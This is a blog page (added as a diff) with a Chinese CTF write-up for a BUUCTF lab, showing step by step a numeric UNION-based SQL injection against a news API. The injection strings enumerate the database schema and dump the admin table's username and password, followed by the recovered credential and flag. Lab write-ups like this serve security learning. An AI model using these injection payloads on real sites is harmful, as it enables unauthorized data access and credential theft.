@@ -1,0 +1,301 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  
+  
+  <title>BUUCTF SQL COURSE 1：联合注入拿管理员密码 | 安全笔记</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+  <meta name="description" content="题目信息 平台：BUUCTF（Basic） 分类：Web 知识点：SQL 注入（数字型、UNION 联合查询） 目标：拿到管理员密码登录后台，获取 Flag  分析靶机打开后是一个 Vue 单页应用（BUU 新闻网），地址栏是 #&#x2F; 形式的路由。这种页面直接在地址栏拼参数没用，服务器收不到 # 后面的内容，真正的数据来自后台 API。 按 F12 打开开发者工具 → Network（网络）→ 筛选">
+<meta property="og:type" content="article">
+<meta property="og:title" content="BUUCTF SQL COURSE 1：联合注入拿管理员密码">
+<meta property="og:url" content="https://yaoqiu742.github.io/2026/12/07/buu-sql-course-1/index.html">
+<meta property="og:site_name" content="安全笔记">
+<meta property="og:description" content="题目信息 平台：BUUCTF（Basic） 分类：Web 知识点：SQL 注入（数字型、UNION 联合查询） 目标：拿到管理员密码登录后台，获取 Flag  分析靶机打开后是一个 Vue 单页应用（BUU 新闻网），地址栏是 #&#x2F; 形式的路由。这种页面直接在地址栏拼参数没用，服务器收不到 # 后面的内容，真正的数据来自后台 API。 按 F12 打开开发者工具 → Network（网络）→ 筛选">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2026-12-07T13:20:00.000Z">
+<meta property="article:modified_time" content="2026-12-07T15:02:47.149Z">
+<meta property="article:author" content="耀湫">
+<meta property="article:tag" content="BUUCTF">
+<meta property="article:tag" content="SQL注入">
+<meta property="article:tag" content="Web">
+<meta name="twitter:card" content="summary">
+  
+    <link rel="alternate" href="/atom.xml" title="安全笔记" type="application/atom+xml">
+  
+  
+    <link rel="shortcut icon" href="/favicon.png">
+  
+  
+  
+<link rel="stylesheet" href="/css/style.css">
+
+  
+    
+<link rel="stylesheet" href="/fancybox/jquery.fancybox.min.css">
+
+  
+  
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/fork-awesome@1.2.0/css/fork-awesome.min.css">
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+
+<body>
+  <div id="container">
+    <div id="wrap">
+      <header id="header">
+  <div id="banner"></div>
+  <div id="header-outer" class="outer">
+    <div id="header-title" class="inner">
+      <h1 id="logo-wrap">
+        <a href="/" id="logo">安全笔记</a>
+      </h1>
+      
+    </div>
+    <div id="header-inner" class="inner">
+      <nav id="main-nav">
+        <a id="main-nav-toggle" class="nav-icon"><span class="fa fa-bars"></span></a>
+        
+          <a class="main-nav-link" href="/">Home</a>
+        
+          <a class="main-nav-link" href="/archives">Archives</a>
+        
+      </nav>
+      <nav id="sub-nav">
+        
+        
+          <a class="nav-icon" href="/atom.xml" title="RSS 订阅"><span class="fa fa-rss"></span></a>
+        
+        <a class="nav-icon nav-search-btn" title="搜索"><span class="fa fa-search"></span></a>
+      </nav>
+      <div id="search-form-wrap">
+        <form action="//google.com/search" method="get" accept-charset="UTF-8" class="search-form"><input type="search" name="q" class="search-form-input" placeholder="搜索"><button type="submit" class="search-form-submit">&#xF002;</button><input type="hidden" name="sitesearch" value="https://yaoqiu742.github.io"></form>
+      </div>
+    </div>
+  </div>
+</header>
+
+      <div class="outer">
+        <section id="main"><article id="post-buu-sql-course-1" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/07/buu-sql-course-1/" class="article-date">
+  <time class="dt-published" datetime="2026-12-07T13:20:00.000Z" itemprop="datePublished">2026-12-07</time>
+</a>
+    
+  <div class="article-category">
+    <a class="article-category-link" href="/categories/CTF-Writeup/">CTF Writeup</a>
+  </div>
+
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 class="p-name article-title" itemprop="headline name">
+      BUUCTF SQL COURSE 1：联合注入拿管理员密码
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <h2 id="题目信息"><a href="#题目信息" class="headerlink" title="题目信息"></a>题目信息</h2><ul>
+<li>平台：BUUCTF（Basic）</li>
+<li>分类：Web</li>
+<li>知识点：SQL 注入（数字型、UNION 联合查询）</li>
+<li>目标：拿到管理员密码登录后台，获取 Flag</li>
+</ul>
+<h2 id="分析"><a href="#分析" class="headerlink" title="分析"></a>分析</h2><p>靶机打开后是一个 Vue 单页应用（BUU 新闻网），地址栏是 <code>#/</code> 形式的路由。这种页面直接在地址栏拼参数没用，服务器收不到 <code>#</code> 后面的内容，真正的数据来自后台 API。</p>
+<p>按 F12 打开开发者工具 → Network（网络）→ 筛选 Fetch&#x2F;XHR，点击「测试新闻1」，抓到请求：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">content_list.php</span><br><span class="line">content_detail.php?id=1</span><br></pre></td></tr></table></figure>
+
+<p>返回 JSON：<code>{&quot;title&quot;:&quot;...&quot;,&quot;content&quot;:&quot;...&quot;}</code>，说明 <code>content_detail.php</code> 的 <code>id</code> 参数就是注入点。</p>
+<h2 id="解题过程"><a href="#解题过程" class="headerlink" title="解题过程"></a>解题过程</h2><h3 id="1-判断注入类型"><a href="#1-判断注入类型" class="headerlink" title="1. 判断注入类型"></a>1. 判断注入类型</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=1 and 1=2</span><br></pre></td></tr></table></figure>
+
+<p>返回 <code>[]</code>（空），而 <code>?id=1</code> 有数据，说明是数字型注入，且条件生效。</p>
+<h3 id="2-判断字段数"><a href="#2-判断字段数" class="headerlink" title="2. 判断字段数"></a>2. 判断字段数</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">?id=1 order by 2     → 正常</span><br><span class="line">?id=1 order by 3     → 空</span><br></pre></td></tr></table></figure>
+
+<p>说明查询结果有 2 列。</p>
+<h3 id="3-确认回显位置"><a href="#3-确认回显位置" class="headerlink" title="3. 确认回显位置"></a>3. 确认回显位置</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=-1 union select 1,2</span><br></pre></td></tr></table></figure>
+
+<p>返回 <code>{&quot;title&quot;:&quot;1&quot;,&quot;content&quot;:&quot;2&quot;}</code>，两列都回显。</p>
+<blockquote>
+<p>用 <code>-1</code> 是为了让原始记录查不到，页面才会显示我们注入的数据。如果写 <code>id=1</code>，前端只取第一行，看到的还是原新闻。</p>
+</blockquote>
+<h3 id="4-获取数据库名"><a href="#4-获取数据库名" class="headerlink" title="4. 获取数据库名"></a>4. 获取数据库名</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=-1 union select 1,database()</span><br></pre></td></tr></table></figure>
+
+<p>得到库名：<code>news</code></p>
+<h3 id="5-获取表名"><a href="#5-获取表名" class="headerlink" title="5. 获取表名"></a>5. 获取表名</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=-1 union select 1,group_concat(table_name) from information_schema.tables where table_schema=&#x27;news&#x27;</span><br></pre></td></tr></table></figure>
+
+<p>得到两张表：<code>admin</code>、<code>contents</code></p>
+<h3 id="6-获取字段名"><a href="#6-获取字段名" class="headerlink" title="6. 获取字段名"></a>6. 获取字段名</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=-1 union select 1,group_concat(table_name,0x3a,column_name) from information_schema.columns where table_schema=&#x27;news&#x27;</span><br></pre></td></tr></table></figure>
+
+<p>结果：</p>
+<ul>
+<li><code>admin</code>：<code>id, username, password</code></li>
+<li><code>contents</code>：<code>id, title, content</code></li>
+</ul>
+<blockquote>
+<p><code>0x3a</code> 是冒号的十六进制写法，用来分隔表名和字段名。</p>
+</blockquote>
+<h3 id="7-查询-contents-表"><a href="#7-查询-contents-表" class="headerlink" title="7. 查询 contents 表"></a>7. 查询 contents 表</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=-1 union select 1,group_concat(title,0x3a,content) from news.contents</span><br></pre></td></tr></table></figure>
+
+<p>只有新闻内容，没有 Flag。</p>
+<h3 id="8-查询-admin-表"><a href="#8-查询-admin-表" class="headerlink" title="8. 查询 admin 表"></a>8. 查询 admin 表</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id=-1 union select 1,group_concat(username,0x3a,password) from news.admin</span><br></pre></td></tr></table></figure>
+
+<p>拿到账号密码：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">admin : 4dh7f51bac203a82f739aa36b4bf169</span><br></pre></td></tr></table></figure>
+
+<h3 id="9-登录后台拿-Flag"><a href="#9-登录后台拿-Flag" class="headerlink" title="9. 登录后台拿 Flag"></a>9. 登录后台拿 Flag</h3><p>回到新闻网首页，点右上角「登录」，用上面的账号密码登录，页面弹出成功提示：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">CTF2&#123;e881801-439c-474e-8789-94424330fd39&#125;</span><br></pre></td></tr></table></figure>
+
+<p>提交通过。</p>
+<h2 id="Flag"><a href="#Flag" class="headerlink" title="Flag"></a>Flag</h2><p><code>CTF2{e881801-439c-474e-8789-94424330fd39}</code></p>
+<h2 id="收获与踩坑"><a href="#收获与踩坑" class="headerlink" title="收获与踩坑"></a>收获与踩坑</h2><ul>
+<li><strong>单页应用的注入点不在地址栏</strong>，要去 F12 的 Network 里找真正的 API 请求。</li>
+<li><strong>UNION 注入时用 <code>id=-1</code></strong>，让原查询为空，否则前端只显示第一行原始数据，看不到注入结果。</li>
+<li><code>group_concat()</code> 一次取多行，<code>0x3a</code> 可以代替冒号做分隔，避免引号被过滤。</li>
+<li>数据库里的「密码」不是 Flag，<strong>它是下一步登录的钥匙</strong>，这类题的完整链路是：注入 → 拿凭据 → 登录 → Flag。</li>
+<li>靶机是临时的，域名每次重启都会变，命令要跟着换。</li>
+</ul>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://yaoqiu742.github.io/2026/12/07/buu-sql-course-1/" data-id="cuid7udTVdhqb4bVChNbzZfeK" data-title="BUUCTF SQL COURSE 1：联合注入拿管理员密码" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/BUUCTF/" rel="tag">BUUCTF</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/SQL%E6%B3%A8%E5%85%A5/" rel="tag">SQL注入</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Web/" rel="tag">Web</a></li></ul>
+
+    </footer>
+  </div>
+  
+    
+<nav id="article-nav">
+  
+  
+    <a href="/2026/12/07/ctfhub-directory-traversal/" id="article-nav-older" class="article-nav-link-wrap">
+      <strong class="article-nav-caption">后一篇</strong>
+      <div class="article-nav-title">CTFHub 信息泄露：目录遍历</div>
+    </a>
+  
+</nav>
+
+  
+</article>
+
+
+</section>
+        
+          <aside id="sidebar">
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">分类</h3>
+    <div class="widget">
+      <ul class="category-list"><li class="category-list-item"><a class="category-list-link" href="/categories/CTF-Writeup/">CTF Writeup</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">标签</h3>
+    <div class="widget">
+      <ul class="tag-list" itemprop="keywords"><li class="tag-list-item"><a class="tag-list-link" href="/tags/BUUCTF/" rel="tag">BUUCTF</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/CTFHub/" rel="tag">CTFHub</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/SQL%E6%B3%A8%E5%85%A5/" rel="tag">SQL注入</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Web/" rel="tag">Web</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E4%BF%A1%E6%81%AF%E6%B3%84%E9%9C%B2/" rel="tag">信息泄露</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">标签云</h3>
+    <div class="widget tagcloud">
+      <a href="/tags/BUUCTF/" style="font-size: 10px;">BUUCTF</a> <a href="/tags/CTFHub/" style="font-size: 10px;">CTFHub</a> <a href="/tags/SQL%E6%B3%A8%E5%85%A5/" style="font-size: 10px;">SQL注入</a> <a href="/tags/Web/" style="font-size: 20px;">Web</a> <a href="/tags/%E4%BF%A1%E6%81%AF%E6%B3%84%E9%9C%B2/" style="font-size: 10px;">信息泄露</a>
+    </div>
+  </div>
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">归档</h3>
+    <div class="widget">
+      <ul class="archive-list"><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/12/">十二月 2026</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">最新文章</h3>
+    <div class="widget">
+      <ul>
+        
+          <li>
+            <a href="/2026/12/07/buu-sql-course-1/">BUUCTF SQL COURSE 1：联合注入拿管理员密码</a>
+          </li>
+        
+          <li>
+            <a href="/2026/12/07/ctfhub-directory-traversal/">CTFHub 信息泄露：目录遍历</a>
+          </li>
+        
+          <li>
+            <a href="/2026/12/05/hello-world/">Hello World</a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+
+  
+</aside>
+        
+      </div>
+      <footer id="footer">
+  
+  <div class="outer">
+    <div id="footer-info" class="inner">
+      
+      &copy; 2026 耀湫<br>
+      Powered by <a href="https://hexo.io/" target="_blank">Hexo</a>
+    </div>
+  </div>
+</footer>
+
+    </div>
+    <nav id="mobile-nav">
+  
+    <a href="/" class="mobile-nav-link">Home</a>
+  
+    <a href="/archives" class="mobile-nav-link">Archives</a>
+  
+</nav>
+    
+
+
+<script src="/js/jquery-3.6.4.min.js"></script>
+
+
+
+  
+<script src="/fancybox/jquery.fancybox.min.js"></script>
+
+
+
+
+<script src="/js/script.js"></script>
+
+
+
+
+
+  </div>
+</body>
+</html>
